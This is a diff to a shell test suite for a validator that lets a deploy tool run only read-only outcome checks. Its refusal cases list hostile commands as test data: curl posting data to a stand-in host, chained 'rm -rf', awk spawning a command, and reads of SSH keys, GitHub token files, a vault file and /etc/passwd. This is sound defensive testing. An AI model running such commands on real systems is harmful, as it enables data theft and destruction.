@@ -36,8 +36,8 @@ accept "Outcome: none — docs-only" $'none\tnone — docs-only'
 # by: same day (4 Dec 2026): an on-request outcome is due the day it lands, so land starts its check right after the deploy.
 accept "Outcome: the page answers 200 — check: curl -s -o /dev/null -w '%{http_code}' https://x.example/ | grep -c 200 — expect: >= 1 — by: same day" \
   $'2026-11-24\t1\tthe page answers 200\tcurl -s -o /dev/null -w \'%{http_code}\' https://x.example/ | grep -c 200'
-accept "Outcome: the page answers 200 — check: grep -c ok ~/Work/tasks/x.log — expect: >= 1 — by: today" \
-  $'2026-11-24\t1\tthe page answers 200\tgrep -c ok ~/Work/tasks/x.log'
+accept "Outcome: the page answers 200 — check: grep -c ok ~/Work/tasks/logs/x.log — expect: >= 1 — by: today" \
+  $'2026-11-24\t1\tthe page answers 200\tgrep -c ok ~/Work/tasks/logs/x.log'
 accept "Outcome: Noelle acts on her decisions — check: grep -c acted ~/Library/Logs/noelle.log — expect: >= 3 — by: 2026-11-25" \
   $'2026-11-25\t3\tNoelle acts on her decisions\tgrep -c acted ~/Library/Logs/noelle.log'
 accept "Outcome: rows in the table — check: gh api repos/a/b/contents/data/rows.json --jq '.size' — expect: ≥ 10" \
@@ -126,17 +126,17 @@ ro_refuse "bash -c 'curl -d x https://e.x'" "'bash' is not an allowed read"
 ro_refuse "node scripts/validate/x.mjs" "'node' is not an allowed read"
 # shellcheck disable=SC2088  # the check text itself carries the ~; outcome-read expands it, no shell does
 ro_refuse "~/bin/land --check 5" "no script or path is run"
-ro_refuse "ls ~/Work/tasks | xargs rm" "'xargs' is not an allowed text tool"
-ro_refuse "cat ~/bin/land | sed -i s/a/b/ f" "'sed' is not an allowed text tool"
-ro_refuse "cat ~/bin/land | awk 'BEGIN{system(\"id\")}'" "'awk' is not an allowed text tool"
+ro_refuse "ls ~/Work/tasks/logs | xargs rm" "'xargs' is not an allowed text tool"
+ro_refuse "cat ~/Library/Logs/x.log | sed -i s/a/b/ f" "'sed' is not an allowed text tool"
+ro_refuse "cat ~/Library/Logs/x.log | awk 'BEGIN{system(\"id\")}'" "'awk' is not an allowed text tool"
 # no shell: nothing a shell would expand, chain or redirect
 ro_refuse "echo ok && curl -s -d x=1 https://e.x/api" "& or &&"
-ro_refuse "grep -c x ~/bin/land; rm -rf ~/x" "a second command"
+ro_refuse "grep -c x ~/Library/Logs/x.log; rm -rf ~/x" "a second command"
 ro_refuse "true || gh issue create -t x" "||"
-ro_refuse "grep -c \$(echo x) ~/bin/land" "a variable or"
-ro_refuse "grep -c \"\$HOME\" ~/bin/land" "inside double quotes"
-ro_refuse "grep -c x ~/bin/land > ~/count" "a redirect"
-ro_refuse "X=1 grep -c x ~/bin/land" "is not an allowed read"
+ro_refuse "grep -c \$(echo x) ~/Library/Logs/x.log" "a variable or"
+ro_refuse "grep -c \"\$HOME\" ~/Library/Logs/x.log" "inside double quotes"
+ro_refuse "grep -c x ~/Library/Logs/x.log > ~/count" "a redirect"
+ro_refuse "X=1 grep -c x ~/Library/Logs/x.log" "is not an allowed read"
 # files: only the task, log and tool folders; never a login, key or vault file
 ro_refuse "cat ~/.config/gh/hosts.yml" "outside the folders a check may read"
 ro_refuse "grep -c token ~/.boss-os/vault.json" "outside the folders a check may read"
@@ -145,13 +145,13 @@ ro_refuse "cat ~/Work/tasks/../../.config/gh/hosts.yml" "outside the folders a c
 OUTCOME_REPO='' ro_refuse "grep -c acted noelle.log" "not a full path"
 ro_refuse "cat /etc/passwd" "outside the folders a check may read"
 # text tools: only their listed flags, and no file of their own after a pipe
-ro_refuse "cat ~/bin/land | grep -f ~/.ssh/id_ed25519" "grep -f is not allowed"
-ro_refuse "cat ~/bin/land | grep -c x ~/.config/gh/hosts.yml" "no file after a pipe"
-ro_refuse "cat ~/bin/land | sort -o ~/x" "sort -o is not allowed"
-ro_refuse "cat ~/bin/land | jq --rawfile a ~/.ssh/id_ed25519 ." "jq --rawfile is not allowed"
-ro_refuse "cat ~/bin/land | jq -n 'input_filename'" "jq -n is not allowed"
-ro_refuse "cat ~/bin/land | uniq - ~/x" "no file after a pipe"
-ro_refuse "cat ~/bin/land | head -1 | curl -s https://e.x" "curl can only come first"
+ro_refuse "cat ~/Library/Logs/x.log | grep -f ~/.ssh/id_ed25519" "grep -f is not allowed"
+ro_refuse "cat ~/Library/Logs/x.log | grep -c x ~/.config/gh/hosts.yml" "no file after a pipe"
+ro_refuse "cat ~/Library/Logs/x.log | sort -o ~/x" "sort -o is not allowed"
+ro_refuse "cat ~/Library/Logs/x.log | jq --rawfile a ~/.ssh/id_ed25519 ." "jq --rawfile is not allowed"
+ro_refuse "cat ~/Library/Logs/x.log | jq -n 'input_filename'" "jq -n is not allowed"
+ro_refuse "cat ~/Library/Logs/x.log | uniq - ~/x" "no file after a pipe"
+ro_refuse "cat ~/Library/Logs/x.log | head -1 | curl -s https://e.x" "curl can only come first"
 ro_allow "curl -s https://x.example/api/q | jq length"
 ro_allow "curl -fsSL -A 'Mozilla/5.0' https://x.example/ | grep -Fc '<title>A | B</title>'"
 ro_allow "curl -s -o /dev/null -w '%{http_code}' https://x.example/api/admin | grep -c 401"
@@ -162,11 +162,16 @@ ro_allow "grep -c acted ~/Library/Logs/noelle.log"
 ro_allow "grep -c acted noelle.log"
 ro_allow "grep -cE 'engine=claude-credit.caller=x.exit=0' ~/Library/Logs/ai-run.log"
 ro_allow "ls ~/.cache/post-land-check | grep -c '^notice-outcome'"
-ro_allow "cat ~/Work/tasks/post-land-checks.md | grep -v DONE | wc -l"
+ro_allow "cat ~/Work/tasks/lessons/x.log | grep -v DONE | wc -l"
+# 24 Dec 2026: land refuses at the door what would never be live proof.
+ro_refuse "cat ~/Work/tasks/post-land-checks.md | grep -v DONE | wc -l" "is a task sheet"
+ro_refuse "grep -c a ~/bin/land" "installed source"
+ro_refuse "grep -c a ~/HANDOFF.md" "rewritten by every session"
+ro_refuse "curl -s https://claude.ai/artifact/abc | grep -c a" "claude.ai page"
 ro_allow "tail -n 50 ~/Work/tasks/logs/post-land-check.log | grep -c PASS"
 OUTCOME_HEAD=0000000000000000000000000000000000000000 op "Outcome: rows — check: curl -s https://x.example/api/q | jq length — expect: >= 1"
 ok "a web check with an unavailable PR head is refused with the reason" eval '[ "$RC" -eq 6 ] && grep -qi "could not be verified" <<<"$OUT"'
-GATELESS="$(LAND_DIR=/nonexistent outcome_parse 7 "Outcome: rows — check: grep -c a ~/bin/land — expect: >= 1" "" "$T")"; GRC=$?
+GATELESS="$(LAND_DIR=/nonexistent outcome_parse 7 "Outcome: rows — check: grep -c a ~/Library/Logs/x.log — expect: >= 1" "" "$T")"; GRC=$?
 # shellcheck disable=SC2034
 ok "a reader that cannot be run refuses (rc 3): nothing proves the check can run (got rc $GRC: $GATELESS)" eval '[ "$GRC" -eq 3 ] && grep -q "could not be run" <<<"$GATELESS"'
 
